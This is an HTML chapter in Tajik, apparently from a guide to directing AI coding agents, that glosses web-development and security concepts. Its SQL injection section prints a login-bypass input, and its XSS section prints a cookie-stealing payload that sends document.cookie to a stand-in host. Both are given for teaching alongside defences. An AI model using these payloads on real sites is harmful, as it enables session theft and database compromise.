@@ -1,0 +1,235 @@
+<section class="chapter">
+  <div class="eyebrow">Луғати амалӣ</div>
+  <h1 id="concepts" data-toc="Мафҳумҳои асосӣ бо забони фаҳмо" data-run="Мафҳумҳои асосӣ">Мафҳумҳои асосӣ бо забони фаҳмо</h1>
+  <p class="lead">Барои идора кардани AI-агент лозим нест, ки шумо ҳамаи ин технологияҳоро аз ёд донед. Аммо бояд фаҳмед, ки онҳо <strong>чӣ</strong> ҳастанд, <strong>чаро</strong> муҳиманд ва <strong>чӣ гуна</strong> кори агентро дар ин самтҳо санҷед. Ҳар мафҳум бо ташбеҳи ҳаётӣ, шарҳ, намуна ва маслиҳат барои кор бо AI оварда шудааст.</p>
+
+  <!-- 1. GIT -->
+  <div class="concept flow-ok">
+    <div class="ch"><h2 id="c-git">Git ва GitHub</h2><span class="tj">системаи назорати версияҳо</span></div>
+    <p><strong>Git</strong> — барномае, ки ҳар тағйироти лоиҳаро ҳамчун «акс» (commit) нигоҳ медорад. Шумо ҳамеша метавонед бинед, ки кӣ, кай ва чӣ тағйир дод, ва ба ҳар ҳолати қаблӣ баргардед. <strong>GitHub</strong> — хидмати онлайн, ки репозиторийи Git-ро дар интернет нигоҳ медорад ва ҳамкорӣ (Pull Request, Code Review, CI) медиҳад. Git — асбоб аст; GitHub — ҷое, ки он дар он ҷо зиндагӣ мекунад.</p>
+    <div class="analogy"><b>Ташбеҳ:</b> Git — мисли «таърихи тағйирот» дар Google Docs, вале барои тамоми лоиҳа ва бо имкони сохтани «шохаҳо» (branch) — нусхаҳои мувозӣ, ки дар онҳо бехатар таҷриба кардан мумкин аст.</div>
+    <table>
+      <thead><tr><th style="width:24%">Мафҳум</th><th>Маъно</th></tr></thead>
+      <tbody>
+        <tr><td>Repository (repo)</td><td>Папкаи лоиҳа бо тамоми таърихи тағйирот</td></tr>
+        <tr><td>Commit</td><td>Сабти тағйирот бо паём: «чӣ ва чаро»</td></tr>
+        <tr><td>Branch</td><td>Шохаи мустақили кор; <code>main</code> — шохаи асосӣ ва ҳамеша кордор</td></tr>
+        <tr><td>Merge</td><td>Муттаҳид кардани як branch бо дигаре</td></tr>
+        <tr><td>Pull Request (PR)</td><td>Дархост барои merge дар GitHub бо имкони review ва CI</td></tr>
+        <tr><td>Push / Pull</td><td>Фиристодан ба GitHub / гирифтан аз GitHub</td></tr>
+        <tr><td><code>.gitignore</code></td><td>Рӯйхати файлҳое, ки ҳеҷ гоҳ ба Git намераванд (<code>.env</code>, <code>node_modules</code>)</td></tr>
+      </tbody>
+    </table>
+<pre><span class="c"># Фармонҳои ҳаррӯза</span>
+git status                      <span class="c"># чӣ тағйир ёфт?</span>
+git diff                        <span class="c"># тағйиротҳо сатр ба сатр</span>
+git add -A && git commit -m <span class="s">"fix(cart): миқдор аз 10 зиёд намешавад"</span>
+git log --oneline -10           <span class="c"># 10 commit-и охирин</span>
+git restore .                   <span class="c"># бекор кардани тағйироти commit-нашуда</span>
+git revert &lt;hash&gt;               <span class="c"># бехатар бекор кардани commit-и мушаххас</span></pre>
+    <div class="ai"><b>Дар Vibe Coding:</b> Git — тугмаи «бекор кардан»-и шумо барои AI. Пеш аз ҳар вазифаи нав commit кунед; баъд аз ҳар қадами муваффақ — commit. Агар агент чизеро вайрон кард, <code>git restore .</code> шуморо дар як сония наҷот медиҳад. Ба агент ҳеҷ гоҳ <code>git push --force</code> ба <code>main</code>-ро иҷозат надиҳед.</div>
+  </div>
+
+  <!-- 2. API -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-api">API</h2><span class="tj">Application Programming Interface — интерфейси барномавӣ</span></div>
+    <p><strong>API</strong> — қоидаҳо ва «дарҳо», ки тавассути онҳо як барнома бо барномаи дигар гап мезанад. Frontend ба Backend дархост мефиристад (<em>request</em>) ва ҷавоб мегирад (<em>response</em>), одатан дар формати <strong>JSON</strong>. API инчунин барои пайваст бо хидматҳои беруна истифода мешавад: пардохт, SMS, харита, AI.</p>
+    <div class="analogy"><b>Ташбеҳ:</b> API — пешхизмат дар тарабхона. Шумо (Frontend) ба ошхона (Backend) намеравед; шумо аз меню (ҳуҷҷати API) фармоиш медиҳед, пешхизмат онро мебарад ва таомро (JSON) меорад.</div>
+<pre><span class="c">→ Request</span>
+<span class="k">GET</span> /api/books?category=poetry&page=1
+<span class="c">← Response 200</span>
+{ <span class="s">"items"</span>: [{ <span class="s">"slug"</span>: <span class="s">"shohnoma"</span>, <span class="s">"title"</span>: <span class="s">"Шоҳнома"</span>, <span class="s">"price"</span>: <span class="s">12000</span> }],
+  <span class="s">"page"</span>: <span class="s">1</span>, <span class="s">"total"</span>: <span class="s">57</span> }</pre>
+    <div class="ai"><b>Дар Vibe Coding:</b> Аввал аз агент контракти API-ро (endpoints, вуруд, ҷавоб, хатоҳо) ҳамчун ҳуҷҷат талаб кунед, баъд код. Endpoints-ро бо Bruno/Postman ё <code>curl</code> санҷед — на танҳо тавассути саҳифа.</div>
+  </div>
+
+  <!-- 3. DATABASE -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-db">Database</h2><span class="tj">базаи маълумот</span></div>
+    <p><strong>Базаи маълумот</strong> — системаи махсус барои нигоҳдорӣ, ҷустуҷӯ ва тағйири маълумот ба таври боэътимод. Базаҳои <strong>релятсионӣ</strong> (PostgreSQL, MySQL) маълумотро дар <strong>ҷадвалҳо</strong> бо сатрҳо (сабтҳо) ва сутунҳо (майдонҳо) нигоҳ медоранд ва байни ҷадвалҳо робита (relation) месозанд. Базаҳои <strong>NoSQL</strong> (MongoDB, Redis) маълумотро ҳамчун ҳуҷҷатҳо ё ҷуфтҳои «калид-қимат» нигоҳ медоранд.</p>
+    <div class="analogy"><b>Ташбеҳ:</b> База — бойгонии муназзам бо ҷевонҳо (ҷадвалҳо), папкаҳо (сатрҳо) ва варақаҳои стандартӣ (сутунҳо). <strong>Primary Key</strong> — рақами беназири ҳар папка; <strong>Foreign Key</strong> — истинод ба папка дар ҷевони дигар; <strong>Index</strong> — феҳристи алифбоӣ барои ёфтани зуд.</div>
+    <p>Хусусиятҳои муҳим: <strong>транзаксияҳо</strong> (ё ҳама, ё ҳеҷ), <strong>маҳдудиятҳо</strong> (<code>UNIQUE</code>, <code>NOT NULL</code>, <code>FOREIGN KEY</code>), ки маълумоти нодурустро худи база рад мекунад, ва <strong>migration</strong>-ҳо — тағйироти схемаи база ҳамчун файлҳо дар Git.</p>
+    <div class="ai"><b>Дар Vibe Coding:</b> Аз агент талаб кунед, ки ҳар тағйири схема танҳо тавассути migration бошад ва пеш аз иҷро SQL-и migration-ро нишон диҳад. Агентро ҳеҷ гоҳ ба базаи production пайваст накунед.</div>
+  </div>
+
+  <!-- 4. SQL -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-sql">SQL</h2><span class="tj">Structured Query Language — забони дархостҳо</span></div>
+    <p><strong>SQL</strong> — забоне, ки бо он ба базаи релятсионӣ мегӯем чӣ кор кунад. Чор амали асосӣ — <strong>CRUD</strong>: Create (<code>INSERT</code>), Read (<code>SELECT</code>), Update (<code>UPDATE</code>), Delete (<code>DELETE</code>). ORM (масалан, Prisma) SQL-ро барои шумо месозад, вале донистани асосҳо барои фаҳмидан ва debug лозим аст.</p>
+<pre><span class="k">CREATE TABLE</span> books (
+  id          <span class="k">SERIAL PRIMARY KEY</span>,
+  title       <span class="k">TEXT NOT NULL</span>,
+  price_diram <span class="k">INTEGER NOT NULL CHECK</span> (price_diram &gt;= <span class="s">0</span>),
+  stock       <span class="k">INTEGER NOT NULL DEFAULT</span> <span class="s">0</span>
+);
+<span class="k">SELECT</span> title, price_diram <span class="k">FROM</span> books
+<span class="k">WHERE</span> stock &gt; <span class="s">0</span> <span class="k">ORDER BY</span> price_diram <span class="k">LIMIT</span> <span class="s">10</span>;     <span class="c">-- 10 китоби арзонтарини дар анбор</span>
+<span class="k">UPDATE</span> books <span class="k">SET</span> stock = stock - <span class="s">1</span> <span class="k">WHERE</span> id = <span class="s">5</span> <span class="k">AND</span> stock &gt; <span class="s">0</span>;
+<span class="k">SELECT</span> u.email, <span class="k">COUNT</span>(o.id) <span class="k">AS</span> orders                <span class="c">-- JOIN: ду ҷадвал якҷоя</span>
+<span class="k">FROM</span> users u <span class="k">LEFT JOIN</span> orders o <span class="k">ON</span> o.user_id = u.id <span class="k">GROUP BY</span> u.email;</pre>
+    <div class="ai"><b>Дар Vibe Coding:</b> Вақте агент SQL-и хом менависад, ду чизро санҷед: оё <code>DELETE</code>/<code>UPDATE</code> шарти <code>WHERE</code> дорад (бе он ҳамаи сатрҳо тағйир меёбанд!) ва оё қиматҳои корбар ҳамчун параметр дода мешаванд (нигаред SQL Injection).</div>
+  </div>
+
+  <!-- 5. AUTHENTICATION -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-authn">Authentication</h2><span class="tj">тасдиқи шахсият — «Ту кистӣ?»</span></div>
+    <p><strong>Authentication</strong> — санҷиши он, ки корбар воқеан ҳамон касест, ки худро муаррифӣ мекунад. Усулҳо: парол, рамзи яккарата (SMS/email), ворид шудан тавассути Google (OAuth), калидҳои биометрӣ (Passkeys) ва омехтаи онҳо — <strong>2FA</strong> (тасдиқи дуомила). Баъд аз тасдиқ сервер ба корбар <strong>сессия</strong> (ID дар cookie) ё <strong>токен</strong> (масалан, JWT) медиҳад, то дар ҳар дархост аз нав парол напурсад.</p>
+    <div class="analogy"><b>Ташбеҳ:</b> Authentication — нишон додани шиноснома дар даромадгоҳи бино. Посбон месанҷад, ки шумо кистед, ва ба шумо корти меҳмон (сессия) медиҳад.</div>
+    <div class="ai"><b>Дар Vibe Coding:</b> Authentication-ро аз сифр «ихтироъ» накунед — китобхонаҳои санҷидашуда (Auth.js, Lucia-услуб, Supabase Auth) истифода баред. Санҷед: cookie <code>HttpOnly</code>, <code>Secure</code>, <code>SameSite</code>; rate limit дар login; паёми ягонаи «Email ё парол нодуруст».</div>
+  </div>
+
+  <!-- 6. AUTHORIZATION -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-authz">Authorization</h2><span class="tj">иҷозат — «Ба ту чӣ мумкин аст?»</span></div>
+    <p><strong>Authorization</strong> — санҷиши он, ки корбари <em>тасдиқшуда</em> ба амали мушаххас ҳуқуқ дорад ё не. Ду сатҳ: <strong>аз рӯи нақш</strong> (RBAC: ADMIN метавонад китоб илова кунад, CUSTOMER — не) ва <strong>аз рӯи соҳибият</strong> (харидор танҳо фармоишҳои <em>худ</em>-ро мебинад). Authentication бе Authorization — дари баста бо калиде, ки ҳамаи ҳуҷраҳоро мекушояд.</p>
+    <div class="analogy"><b>Ташбеҳ:</b> Корти меҳмон шуморо ба бино медарорад (Authentication), вале танҳо ба ошёнаи 3 ва на ба ҳуҷраи директор (Authorization).</div>
+    <table>
+      <thead><tr><th style="width:30%">Амал</th><th>Меҳмон</th><th>Харидор</th><th>Admin</th></tr></thead>
+      <tbody>
+        <tr><td>Дидани каталог</td><td>✓</td><td>✓</td><td>✓</td></tr>
+        <tr><td>Фармоиш додан</td><td>—</td><td>✓</td><td>✓</td></tr>
+        <tr><td>Дидани фармоиш</td><td>—</td><td>танҳо худаш</td><td>ҳама</td></tr>
+        <tr><td>Илова кардани китоб</td><td>—</td><td>—</td><td>✓</td></tr>
+      </tbody>
+    </table>
+    <div class="ai"><b>Дар Vibe Coding:</b> Ин ҷадвалро (матритсаи ҳуқуқҳо) ба агент диҳед ва талаб кунед, ки санҷиш дар <strong>сервер</strong> дар ҳар endpoint бошад. Ҳамеша бо ду ҳисоб санҷед.</div>
+  </div>
+
+  <!-- 7. PASSWORD HASHING -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-hash">Password Hashing</h2><span class="tj">hash кардани паролҳо</span></div>
+    <p><strong>Hash</strong> — функсияи якҷониба: аз парол сатри тасодуфинамо месозад, вале аз ин сатр паролро барқарор кардан ғайриимкон аст. Сервер танҳо hash-ро нигоҳ медорад. Ҳангоми ворид шудан пароли воридшуда аз нав hash мешавад ва бо hash-и нигоҳдошта муқоиса мегардад. Агар базаро дуздида бошанд ҳам, паролҳо ифшо намешаванд.</p>
+    <p>Муҳим: на ҳар hash мувофиқ аст. <code>MD5</code> ва <code>SHA-256</code> барои паролҳо <strong>нодурустанд</strong> — онҳо хеле тезанд ва ҳамлагар миллиардҳо вариантро дар як сония месанҷад. Алгоритмҳои махсуси паролҳо — <strong>Argon2id</strong> (тавсияи OWASP), <strong>bcrypt</strong>, <strong>scrypt</strong> — қасдан сустанд ва ба ҳар парол «намак» (<strong>salt</strong>)-и тасодуфӣ илова мекунанд, то ду пароли якхела hash-ҳои гуногун дошта бошанд.</p>
+<pre><span class="k">import</span> { hash, verify } <span class="k">from</span> <span class="s">"@node-rs/argon2"</span>;
+<span class="k">const</span> stored = <span class="k">await</span> hash(<span class="s">"Paroli-Man-2026"</span>);
+<span class="c">// "$argon2id$v=19$m=19456,t=2,p=1$Qk3...$Xh8..."  ← salt ва параметрҳо дар дохил</span>
+<span class="k">const</span> ok = <span class="k">await</span> verify(stored, inputPassword);   <span class="c">// true / false</span></pre>
+    <div class="ai"><b>Дар Vibe Coding:</b> Дар CLAUDE.md нависед: «Паролҳо танҳо бо Argon2id». Санҷед, ки паролҳо дар логҳо, дар ҷавобҳои API ва дар email-ҳо (масалан, «пароли шумо: …») нестанд. Барқароркунии парол — тавассути токени яккарата, на фиристодани пароли кӯҳна.</div>
+  </div>
+
+  <!-- 8. SQL INJECTION -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-sqli">SQL Injection</h2><span class="tj">тазриқи SQL</span></div>
+    <p><strong>SQL Injection</strong> — ҳамлае, ки дар он ҳамлагар ба майдони вуруд на маълумот, балки қисми фармони SQL менависад. Агар сервер вуруди корбарро бевосита ба сатри SQL «часпонад», фармони ҳамлагар иҷро мешавад: ворид шудан бе парол, дуздидани тамоми база ё нест кардани ҷадвалҳо.</p>
+    <div class="cols">
+      <div class="card bad"><h4 style="color:var(--bad)">Осебпазир</h4>
+<pre style="margin:0"><span class="r">// вуруд: ' OR '1'='1</span>
+<span class="k">const</span> sql = <span class="s">"SELECT * FROM users</span>
+<span class="s">  WHERE email = '"</span> + email + <span class="s">"'"</span>;
+<span class="r">// → WHERE email = '' OR '1'='1'</span>
+<span class="r">// ҳамаи корбарон бармегарданд!</span></pre></div>
+      <div class="card good"><h4 style="color:var(--ok)">Бехатар</h4>
+<pre style="margin:0"><span class="c">// Параметрҳо: маълумот ≠ фармон</span>
+<span class="k">await</span> db.user.findUnique(
+  { where: { email } });
+<span class="c">// ё SQL-и хом бо параметр:</span>
+<span class="k">await</span> db.$queryRaw<span class="s">`SELECT * FROM</span>
+<span class="s">  users WHERE email = ${email}`</span>;</pre></div>
+    </div>
+    <div class="ai"><b>Дар Vibe Coding:</b> Қоида дар CLAUDE.md: «Ҳеҷ гоҳ SQL-ро бо пайваст кардани сатрҳо насоз». Дар код <code>$queryRawUnsafe</code>, <code>+ req.</code> ва template-ҳои SQL-ро ҷустуҷӯ кунед.</div>
+  </div>
+
+  <!-- 9. XSS -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-xss">XSS</h2><span class="tj">Cross-Site Scripting</span></div>
+    <p><strong>XSS</strong> — ҳамлае, ки дар он ҳамлагар JavaScript-и худро ба саҳифаи шумо «ворид» мекунад, масалан, тавассути шарҳ ё номи корбар. Вақте корбари дигар саҳифаро мекушояд, скрипти ҳамлагар дар браузери ӯ бо ҳуқуқҳои ӯ иҷро мешавад: сессияро медуздад, амалҳо иҷро мекунад, формаҳои қалбакӣ нишон медиҳад.</p>
+<pre><span class="c">&lt;!-- Корбар ҳамчун шарҳ менависад: --&gt;</span>
+<span class="r">&lt;img src=x onerror="fetch('https://evil.example/?c='+document.cookie)"&gt;</span>
+<span class="c">// Осебпазир:  el.innerHTML = comment;   ё  dangerouslySetInnerHTML={{__html: comment}}</span>
+<span class="c">// Бехатар:    &lt;p&gt;{comment}&lt;/p&gt;          ← React матнро escape мекунад</span>
+<span class="c">// Агар HTML лозим бошад:  DOMPurify.sanitize(comment)</span></pre>
+    <p>Ҳифзи бисёрқабата: <strong>escape</strong>-и худкор (React), <strong>тозакунӣ</strong> бо DOMPurify барои HTML, <strong>CSP</strong> (Content-Security-Policy), ки скриптҳои бегонаро манъ мекунад, ва cookie-и <code>HttpOnly</code>, ки JavaScript онро хонда наметавонад.</p>
+    <div class="ai"><b>Дар Vibe Coding:</b> Ҷустуҷӯ кунед: <code>dangerouslySetInnerHTML</code>, <code>innerHTML</code>, <code>href={userInput}</code>. Ҳар яке бояд асоснок ва тозашуда бошад.</div>
+  </div>
+
+  <!-- 10. CSRF -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-csrf">CSRF</h2><span class="tj">Cross-Site Request Forgery — дархости қалбакӣ</span></div>
+    <p><strong>CSRF</strong> — ҳамлае, ки дар он сайти бегона браузери корбари <em>воридшуда</em>-ро маҷбур мекунад ба сайти шумо дархост фиристад. Браузер cookie-и сессияро худкор илова мекунад, ва сервер фикр мекунад, ки худи корбар амалро иҷро кард: суроғаро иваз кард, фармоиш дод, паролро тағйир дод.</p>
+    <div class="analogy"><b>Ташбеҳ:</b> Касе ба шумо варақаи тайёри «супориши бонкӣ» медиҳад ва мегӯяд «ин ҷо имзо кунед». Шумо имзо мекунед — ва пул ба ҳисоби ӯ меравад. Имзо ҳақиқӣ аст, вале ният — не.</div>
+    <p>Ҳифз: cookie бо <code>SameSite=Lax</code> ё <code>Strict</code> (браузер онро ба дархостҳои аз сайтҳои бегона намефиристад); <strong>CSRF-токен</strong> дар формаҳо; санҷиши сарлавҳаи <code>Origin</code>; ва ҳеҷ гоҳ тағйир додани маълумот бо <code>GET</code>. Server Actions-и Next.js санҷиши Origin-ро худкор доранд, вале endpoints-и худи шумо бояд санҷида шаванд.</p>
+    <div class="ai"><b>Дар Vibe Coding:</b> Аз агент пурсед: «Кадом endpoints маълумотро тағйир медиҳанд ва чӣ гуна онҳо аз CSRF ҳифз шудаанд?» — ва ҷавобро бо cookie-ҳои воқеӣ дар DevTools санҷед.</div>
+  </div>
+
+  <!-- 11. RESPONSIVE -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-responsive">Responsive Design</h2><span class="tj">тарҳи мутобиқшаванда</span></div>
+    <p><strong>Responsive Design</strong> — тарҳе, ки худ ба худ ба андозаи экран мутобиқ мешавад: дар телефон як сутун, дар планшет ду, дар компютер чор. Абзорҳои асосӣ: <strong>Flexbox</strong> ва <strong>CSS Grid</strong> барои ҷойгиршавӣ, <strong>media queries</strong> барои қоидаҳо аз рӯи андозаи экран, воҳидҳои нисбӣ (<code>%</code>, <code>rem</code>, <code>vw</code>) ва тасвирҳои мутобиқ (<code>srcset</code>).</p>
+<pre><span class="c">&lt;!-- Ҳатмӣ дар &lt;head&gt;, вагарна телефон версияи десктопро хурд мекунад --&gt;</span>
+&lt;meta name=<span class="s">"viewport"</span> content=<span class="s">"width=device-width, initial-scale=1"</span>&gt;
+<span class="c">&lt;!-- Tailwind, mobile-first: 1 сутун → 2 → 4 --&gt;</span>
+&lt;div class=<span class="s">"grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-4"</span>&gt;...&lt;/div&gt;</pre>
+    <div class="ai"><b>Дар Vibe Coding:</b> Дар ҳар промпти Frontend андозаҳоро номбар кунед (375 / 768 / 1280px) ва натиҷаро дар DevTools ва телефони воқеӣ санҷед. Хатои маъмули агент — ҷадвалҳо ва тасвирҳо, ки аз экрани телефон мебароянд.</div>
+  </div>
+
+  <!-- 12. CACHING -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-cache">Caching</h2><span class="tj">кэш — нигоҳдории натиҷаҳои тайёр</span></div>
+    <p><strong>Кэш</strong> — нигоҳ доштани нусхаи маълумот дар ҷои наздиктар ё тезтар, то ҳар дафъа аз нав ҳисоб ё аз дур бор накунем. Сатҳҳо: <strong>браузер</strong> (CSS, JS, тасвирҳо), <strong>CDN</strong> (нусхаҳо дар серверҳои наздик ба корбар), <strong>барнома</strong> (натиҷаи дархостҳои вазнин дар хотира ё Redis), <strong>база</strong> (кэши дохилӣ).</p>
+    <div class="analogy"><b>Ташбеҳ:</b> Ошпаз шӯрборо субҳ дар деги калон мепазад ва тамоми рӯз аз он мекашад (кэш), на ин ки барои ҳар меҳмон аз нав пазад. Аммо агар дорухат тағйир ёбад, дегро бояд нав кунад — ин <strong>invalidation</strong> (бекор кардани кэш) аст, қисми душвортарини кэш.</div>
+<pre><span class="c"># Файлҳои статикӣ бо hash дар ном — абадан кэш</span>
+Cache-Control: public, max-age=31536000, immutable
+<span class="c"># Саҳифаи каталог — 60 сония дар CDN, баъд дар замина нав мешавад</span>
+Cache-Control: public, s-maxage=60, stale-while-revalidate=300
+<span class="c"># Сабад, профил — ҳеҷ гоҳ дар кэши умумӣ</span>
+Cache-Control: private, no-store</pre>
+    <div class="ai"><b>Дар Vibe Coding:</b> Аз агент талаб кунед, ки барои ҳар саҳифа стратегияи кэшро номбар кунад ва асоснок кунад. Хатари асосӣ — кэш кардани маълумоти шахсӣ: ҳамеша бо ду ҳисоб санҷед.</div>
+  </div>
+
+  <!-- 13. TESTING -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-testing">Testing</h2><span class="tj">санҷиши автоматӣ</span></div>
+    <p><strong>Тест</strong> — коди хурде, ки рафтори коди дигарро месанҷад: «агар ба ин функсия X диҳем, бояд Y баргардонад». Тестҳо ҳар бор худкор иҷро мешаванд ва фавран нишон медиҳанд, ки тағйироти нав чизеро вайрон кардааст ё не. Намудҳо: <strong>Unit</strong> (як функсия), <strong>Integration</strong> (якчанд қисм якҷоя), <strong>E2E</strong> (тамоми роҳи корбар дар браузер). Тафсилот дар марҳилаи 9.</p>
+<pre><span class="k">import</span> { describe, it, expect } <span class="k">from</span> <span class="s">"vitest"</span>;
+<span class="k">import</span> { calcDelivery } <span class="k">from</span> <span class="s">"@/lib/services/pricing"</span>;
+
+describe(<span class="s">"calcDelivery (BR-05)"</span>, () =&gt; {
+  it(<span class="s">"аз 300 сомонӣ — ройгон"</span>,   () =&gt; expect(calcDelivery(<span class="s">30_000</span>)).toBe(<span class="s">0</span>));
+  it(<span class="s">"то 300 сомонӣ — 15 сомонӣ"</span>, () =&gt; expect(calcDelivery(<span class="s">29_999</span>)).toBe(<span class="s">1_500</span>));
+});</pre>
+    <div class="ai"><b>Дар Vibe Coding:</b> Тестҳо — тормоз ва супориши дақиқ барои агент. Усули самаранок: «Аввал тестҳоро аз рӯи BR-05 навис, нишон деҳ, ки ноком мешаванд, баъд кодро навис». Ҳеҷ гоҳ иҷозат надиҳед, ки агент тестро барои «сабз» кардан суст кунад.</div>
+  </div>
+
+  <!-- 14. BACKUP -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-backup">Backup</h2><span class="tj">нусхаи эҳтиётӣ</span></div>
+    <p><strong>Backup</strong> — нусхаи маълумот, ки барои барқароркунӣ пас аз фалокат нигоҳ дошта мешавад: хатои инсон (<code>DELETE</code> бе <code>WHERE</code>), хатои барнома, ҳамлаи ransomware, вайрон шудани диск. Ду ченаки муҳим: <strong>RPO</strong> — чӣ қадар маълумотро гум кардан мумкин аст (масалан, 24 соат), <strong>RTO</strong> — чӣ қадар зуд бояд барқарор шавем (масалан, 1 соат).</p>
+    <div class="analogy"><b>Ташбеҳ:</b> Backup — суғурта. Касе ба он фикр намекунад, то рӯзе ки лозим мешавад. Ва дар он рӯз танҳо як савол муҳим аст: оё он воқеан кор мекунад?</div>
+    <ul>
+      <li><strong>Қоидаи 3-2-1:</strong> 3 нусха, 2 намуди нигоҳдорӣ, 1 нусха берун аз сервер.</li>
+      <li><strong>Худкор:</strong> cron ё хидмати база (snapshots, PITR — барқароркунӣ ба ҳар лаҳза).</li>
+      <li><strong>Рамзгузоришуда:</strong> backup ҳамон маълумоти ҳассосро дорад.</li>
+      <li><strong>Санҷидашуда:</strong> барқароркунии амалӣ ҳар моҳ.</li>
+    </ul>
+    <div class="ai"><b>Дар Vibe Coding:</b> Пеш аз ҳар migration-и хатарнок ё амали оммавӣ бо маълумот — backup. Ин қоидаро ба RUNBOOK ва CLAUDE.md нависед.</div>
+  </div>
+
+  <!-- 15. MONITORING -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-monitoring">Monitoring</h2><span class="tj">назорати ҳолати система</span></div>
+    <p><strong>Monitoring</strong> — пайгирии доимии вебсайт дар production, то мушкилро <em>пеш аз корбарон</em> бинед. Чор сутун: <strong>Uptime</strong> (оё сайт кушода мешавад?), <strong>Errors</strong> (кадом хатоҳо рух медиҳанд?), <strong>Metrics</strong> (суръат, CPU, хотира, фармоишҳо дар соат), <strong>Logs</strong> (сабти ҳодисаҳо барои таҳлил). Ҳамаи ин бо <strong>огоҳиҳо</strong> (alerts) пайваст аст.</p>
+    <div class="diagram" style="margin:2mm 0 3mm">
+      <div class="flow">
+        <div class="node">Хато дар сервер<small>02:14</small></div><div class="arrow">→</div>
+        <div class="node pri">Sentry<small>stack trace + контекст</small></div><div class="arrow">→</div>
+        <div class="node amb">Огоҳӣ<small>Telegram, 02:15</small></div><div class="arrow">→</div>
+        <div class="node dark">Ислоҳ<small>то субҳ, на баъд аз шикоят</small></div>
+      </div>
+    </div>
+    <div class="ai"><b>Дар Vibe Coding:</b> Матни хатоҳо аз Sentry беҳтарин вуруд барои агент ҳангоми debugging аст — онро пурра дар промпт гузоред. Логҳо набояд паролҳо, токенҳо ва маълумоти шахсиро дошта бошанд.</div>
+  </div>
+
+  <!-- 16. SSL -->
+  <div class="concept">
+    <div class="ch"><h2 id="c-ssl">SSL / TLS ва HTTPS</h2><span class="tj">пайвасти рамзгузоришуда</span></div>
+    <p><strong>SSL</strong> (номи кӯҳна) ва <strong>TLS</strong> (номи ҳозира) — протоколе, ки пайвасти байни браузер ва серверро рамзгузорӣ мекунад. <strong>HTTPS</strong> = HTTP + TLS. Бе он ҳар касе, ки дар байн аст (Wi-Fi-и ҷамъиятӣ, провайдер), метавонад паролҳо ва маълумотро бинад ва тағйир диҳад. <strong>Сертификат</strong> исбот мекунад, ки сервер воқеан ба домени <code>kitobkhona.tj</code> тааллуқ дорад.</p>
+    <div class="analogy"><b>Ташбеҳ:</b> HTTP — корти почтаи кушода: ҳар почтачӣ онро хонда метавонад. HTTPS — номаи мӯҳрзада дар конверти махсус, ки танҳо гиранда кушода метавонад, ва мӯҳр исбот мекунад, ки он аз кист.</div>
+    <ul>
+      <li>Сертификати ройгон: <strong>Let's Encrypt</strong>; навсозии худкор бо Certbot ё Caddy (ҳар 60–90 рӯз).</li>
+      <li>Ҳамаи трафик ба HTTPS (редирект 301) + сарлавҳаи <strong>HSTS</strong>.</li>
+      <li>Ҳеҷ «mixed content»: ҳамаи тасвирҳо ва скриптҳо низ бо <code>https://</code>.</li>
+      <li>Санҷиш: SSL Labs (баҳои A ё A+).</li>
+    </ul>
+    <div class="ai"><b>Дар Vibe Coding:</b> Дар хостингҳои муосир SSL худкор аст; дар VPS — аз агент конфигуратсияи Caddy ё Nginx + Certbot-ро бо навсозии худкор талаб кунед ва санҷед, ки cookie-ҳо байрақи <code>Secure</code> доранд.</div>
+  </div>
+</section>
